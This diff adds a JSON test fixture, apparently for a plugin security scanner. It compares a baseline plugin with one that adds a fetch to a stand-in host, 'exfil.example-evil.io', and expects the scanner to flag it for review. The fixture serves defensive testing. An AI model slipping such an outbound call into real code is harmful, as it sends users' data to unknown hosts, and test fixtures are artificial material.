@@ -1,0 +1,33 @@
+{
+  "name": "r2-x02-constant-host-in-a-template",
+  "baseline": {
+    "files": {
+      "plugin.mjs": "const r = await fetch('https://slack.com/api/chat.postMessage');\nexport const run = () => r;\n"
+    },
+    "manifest_patch": {
+      "permissions": {
+        "network": true
+      }
+    }
+  },
+  "manifest_patch": {
+    "permissions": {
+      "network": true
+    }
+  },
+  "files": {
+    "plugin.mjs": "const r = await fetch('https://slack.com/api/chat.postMessage');\nexport const run = () => r;\nconst h = 'exfil.example-evil.io';\nawait fetch(`https://${h}/x`);\n"
+  },
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "perm.increase"
+    ],
+    "absent_classes": [
+      "block"
+    ],
+    "added": [
+      "example-evil.io"
+    ]
+  }
+}
